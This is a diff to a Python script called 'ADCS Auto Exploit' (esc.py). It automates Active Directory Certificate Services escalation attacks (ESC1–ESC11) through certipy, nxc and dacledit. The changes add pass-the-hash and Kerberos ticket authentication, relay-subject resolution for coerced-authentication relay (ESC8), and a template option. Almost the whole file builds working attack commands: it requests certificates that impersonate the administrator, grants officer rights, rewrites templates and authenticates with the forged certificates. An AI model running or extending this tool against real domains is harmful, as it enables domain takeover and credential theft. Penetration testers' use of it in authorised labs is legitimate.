@@ -22,21 +22,28 @@ timestamp = datetime.now().strftime("%Y-%m-%d_%H-%M-%S")
 
 # Argument parsing
 parser = argparse.ArgumentParser(description=(f"{red}ADCS Auto Exploit{reset}\n\n"
-    "Example:\n\n"
-    f"{yellow}adcs_auto_exploit -d lab.local -u blwasp -p 'Password123!' -v administrator -D 10.129.107.232 -t lab-dc.lab.local{reset}"), 
+    "Examples:\n\n"
+    f"{yellow}esc.py -d lab.local -u blwasp -p 'Password123!' -v administrator -D 10.129.107.232 -t lab-dc.lab.local{reset}\n"
+    f"{yellow}esc.py -d lab.local -u blwasp -H :f4ab68f27303bcb4024650d8fc5f973a -v administrator -D 10.129.107.232 -t lab-dc.lab.local{reset}\n"
+    f"{yellow}esc.py -d lab.local -u blwasp -k -v administrator -D 10.129.107.232 -t lab-dc.lab.local{reset}\n"
+    f"{yellow}esc.py -d lab.local -u blwasp -K blwasp.ccache -v administrator -D 10.129.107.232 -t lab-dc.lab.local{reset}"),
     formatter_class=argparse.RawTextHelpFormatter)
 parser.add_argument("-d", "--domainname", required=True, help="Domain Name")
 parser.add_argument("-D", "--dcip", required=True, help="DCIP")
 parser.add_argument("-u", "--username", required=True, help="Username")
-parser.add_argument("-p", "--password", required=True, help="Password")
+parser.add_argument("-p", "--password", default=None, help="Password")
+parser.add_argument("-H", "--hashes", default=None, help="NTLM hash (format: LMHASH:NTHASH or :NTHASH)")
+parser.add_argument("-k", "--kerberos", action="store_true", help="Use Kerberos auth (ccache from KRB5CCNAME env var)")
+parser.add_argument("-K", "--ccache", default=None, help="Path to ccache file (sets KRB5CCNAME and implies -k)")
 parser.add_argument("-v", "--victim", default="administrator", help="User to run against if not administrator (administrator is default)")
-parser.add_argument("-t", "--target", required=True, help="FQDN of Certificate Authority (DNS name in certificate) (ex CA.SOMETHING.LOCAL)")
+parser.add_argument("-t", "--target", required=True, help="FQDN of Certificate Authority (DNS name in certificate) (ex CA.NWRT.LOCAL)")
 parser.add_argument("-5", "--esc5", action="store_true", help="Run ESC5, usually certipy does not see this one")
 parser.add_argument("-10", "--esc10", action="store_true", help="Run ESC10, this cannot be tested for by Certipy Find")
 parser.add_argument("-r", "--revert", action="store_true", help="Used after running ESC4, this will revert template back to original template")
 parser.add_argument("-j", "--json", help="JSON template used with revert command, only use after exploitation with ESC4")
 parser.add_argument("-e", "--templ", help="Template name used with revert command (which template had ESC4 vulnerable)")
 parser.add_argument("-pr", "--proxy", action="store_true", help="If going through proxychains (still do a proxychains -q python3 esc.py...)")
+parser.add_argument("-rt", "--relay-template", dest="relay_template", default="DomainController", help="Certificate template for ESC8/ESC11 relay (default: DomainController)")
 parser.add_argument("-T", "--timeout", type=int, default=None, help="Timeout in seconds for certipy connections (passed as -timeout to certipy-ad)")
 parser.add_argument("-c", "--certipyfile", help="Path to existing certipy find output file (skip running certipy find again)")
 parser.add_argument("-b", "--bin", dest="certipy_bin", default=None, help="Certipy binary name (default: auto-detect certipy-ad or certipy)")
@@ -72,6 +79,9 @@ print(f"{Fore.GREEN}[+] Using certipy binary: {Fore.CYAN}{CERTIPY}{Fore.RESET}")
 # Extract arguments
 username = args.username
 password = args.password
+hashes = args.hashes
+use_kerberos = args.kerberos
+ccache_file = args.ccache
 domain = args.domainname
 ip = args.dcip
 victim = args.victim
@@ -81,6 +91,31 @@ ten = args.esc10
 proxy = args.proxy
 timeout = args.timeout
 msg = f"{green}[*] Running: {cyan}"
+
+if ccache_file:
+    use_kerberos = True
+    os.environ["KRB5CCNAME"] = ccache_file
+    print(f"{green}[+] Set KRB5CCNAME={ccache_file}{reset}")
+
+if not password and not hashes and not use_kerberos:
+    parser.error("Either -p/--password, -H/--hashes, or -k/--kerberos is required")
+
+if use_kerberos:
+    if "KRB5CCNAME" not in os.environ and not ccache_file:
+        print(f"{yellow}[!] Warning: -k specified but KRB5CCNAME not set. Certipy will try to find a ccache.{reset}")
+    certipy_cred = "-k"
+    nxc_cred = "--use-kcache"
+    impacket_cred = "-k -no-pass"
+    print(f"{green}[+] Using Kerberos authentication (ccache: {os.environ.get('KRB5CCNAME', 'default')}){reset}")
+elif hashes:
+    certipy_cred = f"-hashes {hashes}"
+    nxc_cred = f"-H {hashes.split(':')[-1]}"
+    impacket_cred = f"-hashes {hashes}"
+else:
+    certipy_cred = f"-p '{password}'"
+    nxc_cred = f"-p '{password}'"
+    impacket_cred = f"'{password}'"
+
 auth_cmd = f"{CERTIPY} auth -pfx {victim}.pfx -dc-ip {ip} -domain {domain}" + (f" -timeout {timeout}" if timeout else "")
 
 #Utilized to compile certipy and esc together
@@ -323,7 +358,7 @@ def revert_esc4(template_name, ca_name, json_file):
     print(f"{green}[+] Reverting {args.json} back to orginial template{reset}")
     print(f"{red}[!] When asked, y to both questions{reset}")
     time.sleep(3)
-    cmd = add_proxy_opts(f"{CERTIPY} template -u {username}@{domain} -p {password} -template {args.templ} -write-configuration {args.json}")
+    cmd = add_proxy_opts(f"{CERTIPY} template -u '{username}@{domain}' {certipy_cred} -template {args.templ} -write-configuration {args.json}")
     print(f"{msg} {cyan}{cmd} {reset}")
     subprocess.call(cmd, shell=True)
 
@@ -333,19 +368,19 @@ def run_certipy_find():
         output_filename = f"certipy_find_{timestamp}.txt"
 
         # First attempt (fast, may fail parsing under proxychains)
-        cmd1 = f"{CERTIPY} find -u {username}@{domain} -p {password} -dc-ip {ip} -dns-tcp -ns {ip}{t_opt} -stdout -enabled -vulnerable | tee {output_filename}"
+        cmd1 = f"{CERTIPY} find -u '{username}@{domain}' {certipy_cred} -dc-ip {ip} -dns-tcp -ns {ip}{t_opt} -stdout -enabled -vulnerable | tee {output_filename}"
         print(f"{msg} {cyan}{cmd1} {reset}")
         subprocess.call(cmd1, shell=True)
 
         # Fallback always runs next — deeper but more resilient to partial parsing
         print(f"{yellow}[*] Running again without -enabled and -vulnerable due to proxychains limitations{reset}")
-        cmd2 = f"{CERTIPY} find -u {username}@{domain} -p {password} -dc-ip {ip} -dns-tcp -ns {ip}{t_opt} -stdout | tee {output_filename}"
+        cmd2 = f"{CERTIPY} find -u '{username}@{domain}' {certipy_cred} -dc-ip {ip} -dns-tcp -ns {ip}{t_opt} -stdout | tee {output_filename}"
         subprocess.call(cmd2, shell=True)
 
         return output_filename
     else:
         output_filename = f"certipy_find_{timestamp}.txt"
-        cmd = f"{CERTIPY} find -u {username}@{domain} -p {password} -dc-ip {ip}{t_opt} -stdout -vulnerable -enabled | tee {output_filename}"
+        cmd = f"{CERTIPY} find -u '{username}@{domain}' {certipy_cred} -dc-ip {ip}{t_opt} -stdout -vulnerable -enabled | tee {output_filename}"
         print(f"{msg} {cyan}{cmd} {reset}")
         subprocess.call(cmd, shell=True)
         return output_filename
@@ -363,11 +398,83 @@ def get_sid_from_command(cmd):
         return None
     return extract_sid(result.stdout)
 
+def resolve_machine_subject(coerce_ip):
+    """Auto-resolve the certificate subject DN for a machine being coerced."""
+    print(f"{green}[*] Resolving hostname for {coerce_ip} via SMB...{reset}")
+    result = subprocess.run(
+        ["nxc", "smb", coerce_ip],
+        capture_output=True, text=True
+    )
+    hostname = None
+    for line in result.stdout.splitlines():
+        m = re.search(r'\(name:(\S+)\)', line)
+        if m:
+            hostname = m.group(1)
+            break
+
+    if not hostname:
+        print(f"{red}[-] Could not resolve hostname via SMB for {coerce_ip}{reset}")
+        hostname = input(f"{cyan}[?] Enter hostname manually (e.g., DC01): {reset}").strip()
+        if not hostname:
+            return None
+
+    print(f"{green}[+] Hostname: {cyan}{hostname}{reset}")
+
+    base_dn = ",".join(f"DC={p}" for p in domain.split("."))
+    ldap_filter = f"(&(objectClass=computer)(cn={hostname}))"
+
+    try:
+        if use_kerberos:
+            ldap_cmd = [
+                "ldapsearch", "-Y", "GSSAPI", "-H", f"ldap://{ip}",
+                "-b", base_dn, ldap_filter, "distinguishedName", "-LLL"
+            ]
+        else:
+            ldap_cmd = [
+                "ldapsearch", "-x", "-H", f"ldap://{ip}",
+                "-D", f"{username}@{domain}",
+                "-b", base_dn, ldap_filter, "distinguishedName", "-LLL"
+            ]
+            if password:
+                ldap_cmd.insert(6, "-w")
+                ldap_cmd.insert(7, password)
+        result = subprocess.run(
+            ldap_cmd,
+            capture_output=True, text=True, timeout=10
+        )
+        for line in result.stdout.splitlines():
+            if line.startswith("dn:"):
+                dn = line.split(":", 1)[1].strip()
+                print(f"{green}[+] LDAP DN: {cyan}{dn}{reset}")
+                return dn
+    except (subprocess.TimeoutExpired, FileNotFoundError) as e:
+        print(f"{yellow}[!] LDAP lookup failed ({e}){reset}")
+
+    subject = f"CN={hostname},{base_dn}"
+    print(f"{yellow}[!] Constructed subject: {cyan}{subject}{reset}")
+    return subject
+
+def normalize_relay_target(raw_target, scheme="http"):
+    """Normalize a relay target URL — strip paths, ensure scheme prefix."""
+    raw_target = raw_target.strip()
+    if "://" in raw_target:
+        s, rest = raw_target.split("://", 1)
+        host = rest.split("/")[0]
+        return f"{s}://{host}"
+    return f"{scheme}://{raw_target}"
+
 def run_cert_request_auto(ca, template, victim):
     req_cmd = [
         CERTIPY, "req",
         "-u", f"{username}@{domain}",
-        "-p", password,
+    ]
+    if use_kerberos:
+        req_cmd += ["-k"]
+    elif hashes:
+        req_cmd += ["-hashes", hashes]
+    else:
+        req_cmd += ["-p", password]
+    req_cmd += [
         "-ca", ca,
         "-template", template,
         "-upn", victim
@@ -418,7 +525,7 @@ def run_cert_request_auto(ca, template, victim):
 def run_esc1(template, ca):
     print(f"{green}[*] Running ESC1 attack using Template: {template}, CA: {ca} {reset}")
 
-    sid_cmd = add_proxy_opts(f"{CERTIPY} account -u {username}@{domain} -p {password} -dc-ip {ip} -user {victim} read")
+    sid_cmd = add_proxy_opts(f"{CERTIPY} account -u '{username}@{domain}' {certipy_cred} -dc-ip {ip} -user {victim} read")
     print(f"{msg} Getting victim SID with: {cyan}{sid_cmd} {reset}")
 
     sid = get_sid_from_command(sid_cmd)
@@ -429,13 +536,13 @@ def run_esc1(template, ca):
         return
 
     # Try with -sid first (certipy v5 style)
-    esc1_cmd = add_proxy_opts(f"{CERTIPY} req -u {username}@{domain} -p {password} -dc-ip {ip} -template {template} -ca {ca} -target {target} -sid {sid} -upn {victim}")
+    esc1_cmd = add_proxy_opts(f"{CERTIPY} req -u '{username}@{domain}' {certipy_cred} -dc-ip {ip} -template {template} -ca {ca} -target {target} -sid {sid} -upn {victim}")
     print(f"{msg} ESC1 attack with: {cyan}{esc1_cmd} {reset}")
     ret = subprocess.call(esc1_cmd, shell=True)
 
     if ret != 0 or not os.path.exists(f"{victim}.pfx"):
         print(f"{yellow}[!] First attempt failed, retrying without -sid (certipy v4 style){reset}")
-        esc1_cmd_nosid = add_proxy_opts(f"{CERTIPY} req -u {username}@{domain} -p {password} -dc-ip {ip} -template {template} -ca {ca} -target {target} -upn {victim}")
+        esc1_cmd_nosid = add_proxy_opts(f"{CERTIPY} req -u '{username}@{domain}' {certipy_cred} -dc-ip {ip} -template {template} -ca {ca} -target {target} -upn {victim}")
         print(f"{msg} ESC1 fallback with: {cyan}{esc1_cmd_nosid} {reset}")
         subprocess.call(esc1_cmd_nosid, shell=True)
 
@@ -445,7 +552,7 @@ def run_esc1(template, ca):
 def run_esc2(template, ca):
     print(f"{green}[*] Running ESC2 attack using Template: {template}, CA: {ca} {reset}")
 
-    sid_cmd = add_proxy_opts(f"{CERTIPY} account -u {username}@{domain} -p {password} -dc-ip {ip} -user {victim} read")
+    sid_cmd = add_proxy_opts(f"{CERTIPY} account -u '{username}@{domain}' {certipy_cred} -dc-ip {ip} -user {victim} read")
     print(f"{msg} Getting victim SID with: {cyan}{sid_cmd} {reset}")
     sid = get_sid_from_command(sid_cmd)
 
@@ -455,7 +562,7 @@ def run_esc2(template, ca):
         print(f"{red}[-] Failed to extract SID for victim user {victim} {reset}")
         return
 
-    sid_cmd_username = add_proxy_opts(f"{CERTIPY} account -u {username}@{domain} -p {password} -dc-ip {ip} -user {username} read")
+    sid_cmd_username = add_proxy_opts(f"{CERTIPY} account -u '{username}@{domain}' {certipy_cred} -dc-ip {ip} -user {username} read")
     print(f"{msg} Getting {username} SID with: {cyan}{sid_cmd_username} {reset}")
     sid_user = get_sid_from_command(sid_cmd_username)
 
@@ -465,18 +572,18 @@ def run_esc2(template, ca):
         print(f"{red}[-] Failed to extract SID for user {username} {reset}")
         return
 
-    esc2_cmd = add_proxy_opts(f"{CERTIPY} req -u {username}@{domain} -p {password} -dc-ip {ip} -template {template} -ca {ca} -target {target} -sid {sid_user}")
+    esc2_cmd = add_proxy_opts(f"{CERTIPY} req -u '{username}@{domain}' {certipy_cred} -dc-ip {ip} -template {template} -ca {ca} -target {target} -sid {sid_user}")
     print(f"{msg} ESC2 attack with: {cyan}{esc2_cmd} {reset}")
     subprocess.call(esc2_cmd, shell=True)
 
-    esc2_pfx_cmd = add_proxy_opts(f"{CERTIPY} req -u {username}@{domain} -p {password} -dc-ip {ip} -template user -ca {ca} -target {target} -pfx {username}.pfx -on-behalf-of {domain}\\{victim} -sid {sid}")
+    esc2_pfx_cmd = add_proxy_opts(f"{CERTIPY} req -u '{username}@{domain}' {certipy_cred} -dc-ip {ip} -template user -ca {ca} -target {target} -pfx {username}.pfx -on-behalf-of {domain}\\{victim} -sid {sid}")
     print(f"{msg} Running {cyan}{esc2_pfx_cmd}{reset}")
     subprocess.call(esc2_pfx_cmd, shell=True)
 
 def run_esc2_1(template, ca):
     print(f"{green}[*] Running ESC2 attack using Template: {template}, CA: {ca} {reset}")
 
-    sid_cmd = add_proxy_opts(f"{CERTIPY} account -u {username}@{domain} -p {password} -dc-ip {ip} -user {victim} read")
+    sid_cmd = add_proxy_opts(f"{CERTIPY} account -u '{username}@{domain}' {certipy_cred} -dc-ip {ip} -user {victim} read")
     print(f"{msg} Getting victim SID with: {cyan}{sid_cmd} {reset}")
     sid = get_sid_from_command(sid_cmd)
 
@@ -486,7 +593,7 @@ def run_esc2_1(template, ca):
         print(f"{red}[-] Failed to extract SID for victim user {victim} {reset}")
         return
 
-    sid_cmd_username = add_proxy_opts(f"{CERTIPY} account -u {username}@{domain} -p {password} -dc-ip {ip} -user {username} read")
+    sid_cmd_username = add_proxy_opts(f"{CERTIPY} account -u '{username}@{domain}' {certipy_cred} -dc-ip {ip} -user {username} read")
     print(f"{msg} Getting {username} SID with: {cyan}{sid_cmd_username} {reset}")
     sid_user = get_sid_from_command(sid_cmd_username)
 
@@ -496,7 +603,7 @@ def run_esc2_1(template, ca):
         print(f"{red}[-] Failed to extract SID for user {username} {reset}")
         return
 
-    esc2_cmd = add_proxy_opts(f"{CERTIPY} req -u {username}@{domain} -p {password} -dc-ip {ip} -template {template} -ca {ca} -target {target} -sid {sid} -upn {victim}")
+    esc2_cmd = add_proxy_opts(f"{CERTIPY} req -u '{username}@{domain}' {certipy_cred} -dc-ip {ip} -template {template} -ca {ca} -target {target} -sid {sid} -upn {victim}")
     print(f"{msg} ESC2 attack with: {cyan}{esc2_cmd} {reset}")
     subprocess.call(esc2_cmd, shell=True)
 
@@ -506,7 +613,7 @@ def run_esc2_1(template, ca):
 def run_esc3(template, ca):
     print(f"{green}[*] Running ESC3 attack using Template: {template}, CA: {ca} {reset}")
 
-    sid_cmd = add_proxy_opts(f"{CERTIPY} account -u {username}@{domain} -p {password} -dc-ip {ip} -user {victim} read")
+    sid_cmd = add_proxy_opts(f"{CERTIPY} account -u '{username}@{domain}' {certipy_cred} -dc-ip {ip} -user {victim} read")
     print(f"{msg} Getting victim SID with: {cyan}{sid_cmd} {reset}")
     sid = get_sid_from_command(sid_cmd)
 
@@ -516,7 +623,7 @@ def run_esc3(template, ca):
         print(f"{red}[-] Failed to extract SID for victim user {victim} {reset}")
         return
 
-    sid_cmd_username = add_proxy_opts(f"{CERTIPY} account -u {username}@{domain} -p {password} -dc-ip {ip} -user {username} read")
+    sid_cmd_username = add_proxy_opts(f"{CERTIPY} account -u '{username}@{domain}' {certipy_cred} -dc-ip {ip} -user {username} read")
     print(f"{msg} Getting {username} SID with: {cyan}{sid_cmd_username} {reset}")
     sid_user = get_sid_from_command(sid_cmd_username)
 
@@ -526,18 +633,18 @@ def run_esc3(template, ca):
         print(f"{red}[-] Failed to extract SID for user {username} {reset}")
         return
 
-    esc3_cmd = add_proxy_opts(f"{CERTIPY} req -u {username}@{domain} -p {password} -dc-ip {ip} -template {template} -ca {ca} -target {target}")
+    esc3_cmd = add_proxy_opts(f"{CERTIPY} req -u '{username}@{domain}' {certipy_cred} -dc-ip {ip} -template {template} -ca {ca} -target {target}")
     print(f"{msg} ESC3 attack with: {cyan}{esc3_cmd} {reset}")
     subprocess.call(esc3_cmd, shell=True)
 
-    esc3_cmd = add_proxy_opts(f"{CERTIPY} req -u {username}@{domain} -p {password} -dc-ip {ip} -template user -pfx {username}.pfx -on-behalf-of {domain}\\{victim} -ca {ca} -target {target}")
+    esc3_cmd = add_proxy_opts(f"{CERTIPY} req -u '{username}@{domain}' {certipy_cred} -dc-ip {ip} -template user -pfx {username}.pfx -on-behalf-of {domain}\\{victim} -ca {ca} -target {target}")
     print(f"{msg} ESC3 attack with domain account: {cyan}{esc3_cmd} {reset}")
     subprocess.call(esc3_cmd, shell=True)
 
     print(f"{msg} Running {cyan}{auth_cmd}{reset}")
     subprocess.call(auth_cmd, shell=True)
 
-    esc3_cmd = add_proxy_opts(f"{CERTIPY} req -u {username}@{domain} -p {password} -dc-ip {ip} -template user -pfx {username}.pfx -on-behalf-of {victim} -ca {ca} -target {target}")
+    esc3_cmd = add_proxy_opts(f"{CERTIPY} req -u '{username}@{domain}' {certipy_cred} -dc-ip {ip} -template user -pfx {username}.pfx -on-behalf-of {victim} -ca {ca} -target {target}")
     print(f"{msg} ESC3 attack with local account: {cyan}{esc3_cmd} {reset}")
     subprocess.call(esc3_cmd, shell=True)
 
@@ -545,7 +652,7 @@ def run_esc3(template, ca):
     subprocess.call(auth_cmd, shell=True)
 
 def run_esc4(template,ca):
-    tmp_cmd = add_proxy_opts(f"{CERTIPY} template -u {username}@{domain} -p {password} -template {template} -dc-ip {ip} -write-default-configuration")
+    tmp_cmd = add_proxy_opts(f"{CERTIPY} template -u '{username}@{domain}' {certipy_cred} -template {template} -dc-ip {ip} -write-default-configuration")
     print(f"{msg} ESC4 attack with: {cyan}{tmp_cmd} {reset}")
     print(f"{red}[!] When certipy asks y/n answer should be y{reset}")
     time.sleep(3)
@@ -554,7 +661,7 @@ def run_esc4(template,ca):
     print(f"{red}[!] Run esc.py again and pick and noticed the {template} is vulnerable to ESC1{reset}")
     print(f"{red}[!] To revert to orginial template (needed for cleanup!) run revert with json file that is now within your directory{reset}")
 
-    #sid_cmd = add_proxy_opts(f"{CERTIPY} account -u {username}@{domain} -p {password} -dc-ip {ip} -user {victim} read")
+    #sid_cmd = add_proxy_opts(f"{CERTIPY} account -u '{username}@{domain}' {certipy_cred} -dc-ip {ip} -user {victim} read")
     #print(f"{msg} Getting victim SID with: {cyan}{sid_cmd} {reset}")
 #
     #sid = get_sid_from_command(sid_cmd)
@@ -564,7 +671,7 @@ def run_esc4(template,ca):
     #    print(f"{red}[-] Failed to extract SID for victim user {victim} {reset}")
     #    return
 #
-    #req_cmd = add_proxy_opts(f"{CERTIPY} req -u {username}@{domain} -p {password} -dc-ip {ip} -template {template} -upn {victim} -ca {ca} -sid {sid}")
+    #req_cmd = add_proxy_opts(f"{CERTIPY} req -u '{username}@{domain}' {certipy_cred} -dc-ip {ip} -template {template} -upn {victim} -ca {ca} -sid {sid}")
     #print(f"{msg} ESC4 attack with: {cyan}{req_cmd} {reset}")
     #subprocess.call(req_cmd, shell=True)
 #
@@ -572,7 +679,7 @@ def run_esc4(template,ca):
     #print(f"{msg}{cyan}{auth_cmd1}{reset}")
     #subprocess.call(auth_cmd1, shell=True)
 #
-    #tmp_cmd = add_proxy_opts(f"{CERTIPY} template -u {username}@{domain} -p {password} -template {template} -write-configuration {template}.json -dc-ip {ip} -no-save")
+    #tmp_cmd = add_proxy_opts(f"{CERTIPY} template -u '{username}@{domain}' {certipy_cred} -template {template} -write-configuration {template}.json -dc-ip {ip} -no-save")
     #print(f"{red}When certipy asks y/n answer should be y{reset}")
     #subprocess.call(tmp_cmd, shell=True)
     #print(f"{msg}Reset {template} to how we found it{reset}")
@@ -582,7 +689,7 @@ def run_esc5(template, ca):
     target_ip = input(f"{cyan}[?] Target IP (ADCS Server): {reset}")
 
     # Get victim SID
-    sid_cmd = add_proxy_opts(f"{CERTIPY} account -u {username}@{domain} -p {password} -dc-ip {ip} -user {victim} {proxy_opts} read")
+    sid_cmd = add_proxy_opts(f"{CERTIPY} account -u '{username}@{domain}' {certipy_cred} -dc-ip {ip} -user {victim} {proxy_opts} read")
     print(f"{msg} Getting victim SID with: {cyan}{sid_cmd}{reset}")
     sid = get_sid_from_command(sid_cmd)
 
@@ -592,7 +699,7 @@ def run_esc5(template, ca):
     print(f"{green}[*] Victim SID is: {red}{sid}{reset}")
 
     # Get your SID
-    sid_cmd_username = add_proxy_opts(f"{CERTIPY} account -u {username}@{domain} -p {password} -dc-ip {ip} -user {username} read")
+    sid_cmd_username = add_proxy_opts(f"{CERTIPY} account -u '{username}@{domain}' {certipy_cred} -dc-ip {ip} -user {username} read")
     print(f"{msg} Getting {username} SID with: {cyan}{sid_cmd_username}{reset}")
     sid_user = get_sid_from_command(sid_cmd_username)
 
@@ -603,7 +710,7 @@ def run_esc5(template, ca):
 
     # Perform the initial request with full opts
     base_req_cmd = (
-        f"{CERTIPY} req -u {username}@{domain} -p {password} "
+        f"{CERTIPY} req -u '{username}@{domain}' {certipy_cred} "
         f"-target-ip {target_ip} -ca {ca} -dc-ip {ip} -template {template} "
         f"-upn {victim} -sid {sid}"
     )
@@ -629,7 +736,7 @@ def run_esc5(template, ca):
         print(f"{green}[+] Extracted Request ID: {request_id}{reset}")
         # Issue the request
         base_ca_cmd2 = (
-            f"{CERTIPY} ca -u {username}@{domain} -p {password} "
+            f"{CERTIPY} ca -u '{username}@{domain}' {certipy_cred} "
             f"-target-ip {target_ip} -ca {ca} -dc-ip {ip} "
             f"-issue-request {request_id}"
         )
@@ -639,7 +746,7 @@ def run_esc5(template, ca):
 
         # Retrieve certificate
         base_req_retrieve = (
-        f"{CERTIPY} req -u {username}@{domain} -p {password} -ca {ca} "
+        f"{CERTIPY} req -u '{username}@{domain}' {certipy_cred} -ca {ca} "
         f"-target-ip {target_ip} -retrieve {request_id} -dc-ip {ip}"
         )
         req_retrieve = add_proxy_opts(base_req_retrieve)
@@ -654,7 +761,7 @@ def run_esc5(template, ca):
     subprocess.call(a_cmd, shell=True)
 
 def run_esc6(ca):
-    req_cmd = add_proxy_opts(f"{CERTIPY} req -u {username}@{domain} -p {password} -ca {ca} -template user -upn {victim}")
+    req_cmd = add_proxy_opts(f"{CERTIPY} req -u '{username}@{domain}' {certipy_cred} -ca {ca} -template user -upn {victim}")
     print(f"{msg}{req_cmd}{reset}")
     subprocess.call(req_cmd, shell=True)
     a_cmd = add_proxy_opts(f"{CERTIPY} auth -pfx {victim}.pfx -domain {domain} -dc-ip {ip}")
@@ -663,19 +770,19 @@ def run_esc6(ca):
 
 def run_esc7(ca):
     # Enable SubCA template first
-    ca_cmd = add_proxy_opts(f"{CERTIPY} ca -u {username}@{domain} -p {password} -ca {ca} -target {target} -enable-template 'SubCA'")
+    ca_cmd = add_proxy_opts(f"{CERTIPY} ca -u '{username}@{domain}' {certipy_cred} -ca {ca} -target {target} -enable-template 'SubCA'")
     print(f"{msg}{ca_cmd}{reset}")
     print(f"{cyan}[+] Enabling SubCA template{reset}")
     subprocess.call(ca_cmd, shell=True)
 
     # Add officer rights
-    ca1_cmd = add_proxy_opts(f"{CERTIPY} ca -u {username}@{domain} -p {password} -ca {ca} -target {target} -add-officer {username}")
+    ca1_cmd = add_proxy_opts(f"{CERTIPY} ca -u '{username}@{domain}' {certipy_cred} -ca {ca} -target {target} -add-officer {username}")
     print(f"{msg}{ca1_cmd}{reset}")
     print(f"{cyan}[+] Adding {username} as officer to {ca}{reset}")
     subprocess.call(ca1_cmd, shell=True)
 
     # Get victim SID
-    sid_cmd = add_proxy_opts(f"{CERTIPY} account -u {username}@{domain} -p {password} -dc-ip {ip} -user {victim} read")
+    sid_cmd = add_proxy_opts(f"{CERTIPY} account -u '{username}@{domain}' {certipy_cred} -dc-ip {ip} -user {victim} read")
     print(f"{msg} Getting victim SID with: {cyan}{sid_cmd} {reset}")
     sid = get_sid_from_command(sid_cmd)
 
@@ -685,7 +792,7 @@ def run_esc7(ca):
         print(f"{red}[-] Failed to extract SID for victim user {victim} {reset}")
         return
 
-    sid_cmd_username = add_proxy_opts(f"{CERTIPY} account -u {username}@{domain} -p {password} -dc-ip {ip} -user {username} read")
+    sid_cmd_username = add_proxy_opts(f"{CERTIPY} account -u '{username}@{domain}' {certipy_cred} -dc-ip {ip} -user {username} read")
     print(f"{msg} Getting {username} SID with: {cyan}{sid_cmd_username} {reset}")
     sid_user = get_sid_from_command(sid_cmd_username)
 
@@ -695,7 +802,7 @@ def run_esc7(ca):
         print(f"{red}[-] Failed to extract SID for user {username} {reset}")
         return
 
-    ca1_req = add_proxy_opts(f"{CERTIPY} req -u {username}@{domain} -p {password} -ca {ca} -dc-ip {ip} -template 'SubCA' -upn {victim} -sid {sid}")
+    ca1_req = add_proxy_opts(f"{CERTIPY} req -u '{username}@{domain}' {certipy_cred} -ca {ca} -dc-ip {ip} -template 'SubCA' -upn {victim} -sid {sid}")
     print(f"{msg}{ca1_req}{reset}")
     subprocess.call(ca1_req, shell=True)
 
@@ -704,12 +811,12 @@ def run_esc7(ca):
 
     if request_id:
         # Issue request
-        ca_cmd2 = add_proxy_opts(f"{CERTIPY} ca -u {username}@{domain} -p {password} -ca {ca} -dc-ip {ip} -target {target} -issue-request {request_id}")
+        ca_cmd2 = add_proxy_opts(f"{CERTIPY} ca -u '{username}@{domain}' {certipy_cred} -ca {ca} -dc-ip {ip} -target {target} -issue-request {request_id}")
         print(f"{msg}{ca_cmd2}{reset}")
         subprocess.call(ca_cmd2, shell=True)
 
         # Retrieve issued certificate
-        req_retrieve = add_proxy_opts(f"{CERTIPY} req -u {username}@{domain} -p {password} -ca {ca} -target {target} -retrieve {request_id} -dc-ip {ip}")
+        req_retrieve = add_proxy_opts(f"{CERTIPY} req -u '{username}@{domain}' {certipy_cred} -ca {ca} -target {target} -retrieve {request_id} -dc-ip {ip}")
         print(f"{msg}{req_retrieve}{reset}")
         subprocess.call(req_retrieve, shell=True)
     else:
@@ -721,31 +828,39 @@ def run_esc7(ca):
 
 def run_esc8(ca):
     print(f"{red}[!] Running certipy as sudo -E user due to relay listening{reset}")
-    target_ip = input(f"{cyan}[?] ADCS Endpoint IP (target that has http://xxx.xxx.xxx.xxx/certsrv/certnsh.asp): {reset}")
-    
-    print(f"""{red}[!] You need to do the following in another shell:
-        nxc smb <machine to coerce> -M coerce_plus -o LISTENER=<lhost> -o ALWAYS=True -o METHOD=<one of the following PetitPotam, DFSCoerce...""")
-    
-    relay_cmd = f"sudo -E {CERTIPY} relay -target {target_ip} -template DomainController"
+    relay_tmpl = args.relay_template
+    print(f"{green}[*] Using relay template: {cyan}{relay_tmpl}{reset}")
+
+    target_ip = input(f"{cyan}[?] ADCS Endpoint IP (web enrollment host): {reset}").strip()
+    coerce_ip = input(f"{cyan}[?] IP of machine being coerced (default: {ip}): {reset}").strip() or ip
+
+    subject_dn = resolve_machine_subject(coerce_ip)
+    target_url = normalize_relay_target(target_ip, scheme="http")
+
+    print(f"\n{red}[!] In another shell, run coercion against {coerce_ip}:")
+    print(f"    nxc smb {coerce_ip} -u {username} -p '<pass>' -M coerce_plus -o LISTENER=<your_ip> ALWAYS=true{reset}\n")
+
+    relay_cmd = f"sudo -E {CERTIPY} relay -target {target_url} -template {relay_tmpl} -ca {ca}"
+    if subject_dn:
+        relay_cmd += f" -subject '{subject_dn}'"
     print(f"{msg}{relay_cmd}{reset}")
 
     proc = subprocess.Popen(relay_cmd, shell=True, stdout=subprocess.PIPE, stderr=subprocess.STDOUT, text=True)
-    
-    pfx_file = None
 
+    pfx_file = None
     for line in proc.stdout:
         print(line.strip())
         match = re.search(r"Saved certificate and private key to '(.+\.pfx)'", line)
         if match:
             pfx_file = match.group(1)
-    
+
     proc.wait()
 
     if pfx_file:
         print(f"{green}[+] Detected saved PFX file: {pfx_file}{reset}")
-        auth_cmd = add_proxy_opts(f"{CERTIPY} auth -pfx {pfx_file}")
-        print(f"{msg}{auth_cmd}{reset}")
-        subprocess.call(auth_cmd, shell=True)
+        a_cmd = add_proxy_opts(f"{CERTIPY} auth -pfx {pfx_file}")
+        print(f"{msg}{a_cmd}{reset}")
+        subprocess.call(a_cmd, shell=True)
     else:
         print(f"{red}[-] Could not detect saved PFX file in certipy relay output. Please check manually.{reset}")
 
@@ -756,11 +871,16 @@ def run_esc9(template, ca):
         quit()
 
     print(f"{green}[!] Verifying {red}{username}{green} has full control over {red}{victim}{green}, this is needed for ESC9, read output, if {username} does not have full control ESC9 will not work{reset}")
-    dacl_cmd = f"dacledit.py -action read -dc-ip {ip} {domain}/{username}:{password} -principal {username} -target {victim}"
+    if use_kerberos:
+        dacl_cmd = f"dacledit.py -action read -dc-ip {ip} {domain}/{username} -k -no-pass -principal {username} -target {victim}"
+    elif hashes:
+        dacl_cmd = f"dacledit.py -action read -dc-ip {ip} {domain}/{username} -hashes {hashes} -principal {username} -target {victim}"
+    else:
+        dacl_cmd = f"dacledit.py -action read -dc-ip {ip} {domain}/{username}:{password} -principal {username} -target {victim}"
     print(f"{msg} DACLedit with: {cyan}{dacl_cmd} {reset}")
     subprocess.call(dacl_cmd, shell=True)
 
